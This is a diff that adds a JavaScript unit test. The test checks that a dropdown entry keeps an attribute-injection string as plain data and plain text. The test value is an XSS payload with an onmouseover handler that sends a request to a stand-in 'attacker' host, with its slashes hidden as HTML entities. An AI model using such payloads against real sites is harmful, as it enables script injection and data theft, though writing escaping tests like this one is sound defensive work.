@@ -85,6 +85,23 @@ describe('addDropDownEntry', () => {
     expect(Term.fromJSON(JSON.parse(entry.dataset.value))).toEqual(term);
   });
 
+  test('keeps a value with an attribute injection without angle brackets and with HTML entities as data', () => {
+    // closes the single-quoted attribute with "'" only and adds an event handler; "/" is not allowed in attribute
+    // keys, so "//" is written as HTML entities which an HTML parser would decode
+    const key = 'x\' onmouseover=\'window.__xss=1;(new Image).src=`http:&#47;&#47;attacker&#47;c?u=`&#47;&#47;';
+    const term = new Term(FilterType.PROP_LIKE, `/attributes/${key}`, '_context.path', 'Path');
+    const target = newTarget();
+
+    addDropDownEntry(target, term.toString(), false, JSON.stringify(term));
+
+    const entry = onlyEntryOf(target);
+    expect(entry.children).toHaveLength(0);
+    expect(entry.dataset).toEqual({value: JSON.stringify(term)});
+    expect(entry.dataset.value).toContain('&#47;&#47;');
+    expect(Term.fromJSON(JSON.parse(entry.dataset.value))).toEqual(term);
+    expect(entry.textContent).toBe(term.toString());
+  });
+
   test('shows a label containing HTML as text', () => {
     const target = newTarget();
 
